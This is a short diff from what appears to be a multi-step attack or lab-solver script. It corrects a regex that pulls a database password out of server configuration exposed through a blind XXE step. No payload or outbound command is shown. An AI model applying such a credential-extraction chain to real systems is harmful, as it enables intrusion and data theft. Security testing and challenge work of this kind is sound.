@@ -414,7 +414,7 @@ def main() -> None:
 
         print("[2/6] Blind XXE and source disclosure", flush=True)
         disclosed_config = trigger_xxe(account, server)
-        db_match = re.search(r"COLLECT_DB_PASS\\s*=\\s*['\\\"]([^'\\\"]+)['\\\"]", disclosed_config)
+        db_match = re.search(r"COLLECT_DB_PASS\s*=\s*['\"]([^'\"]+)['\"]", disclosed_config)
         check(db_match is not None, "XXE-disclosed configuration contains the database credential")
         db_password = db_match.group(1)
 
